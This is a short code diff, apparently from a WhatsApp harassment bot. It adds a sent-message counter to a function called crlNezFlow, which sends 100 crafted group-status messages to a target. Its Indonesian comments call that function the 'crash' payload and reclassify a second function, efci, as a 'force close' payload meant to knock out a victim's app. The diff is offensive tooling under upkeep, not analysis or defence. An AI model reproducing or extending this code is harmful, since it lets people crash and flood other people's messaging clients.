@@ -660,6 +660,7 @@ async function crlNezFlow(sock, target) {
         upload: sock.waUploadToServer
     });
 
+    let totalSent = 0;
     for (let i = 0; i < 100; i++) {
         await sock.relayMessage(target, {
             groupStatusMessageV2: {
@@ -693,12 +694,14 @@ async function crlNezFlow(sock, target) {
           participant: true,
           noSelfSync: true,
         });
+        totalSent++;
     }
+    return totalSent;
 }
 
 // ---------------------------------------------------------------------------
-// [SEMENTARA] Payload crsh alternatif yang sudah terbukti di production.
-// crlNezFlow di atas tetap disimpan supaya bisa dikembalikan kapan saja.
+// Payload FORCE CLOSE (efci) — dulu dipakai sementara sebagai crsh, sekarang
+// menjadi payload tersendiri. crlNezFlow di atas tetap dipakai untuk crsh.
 // ---------------------------------------------------------------------------
 async function efci(sock, target) {
   const msg = {
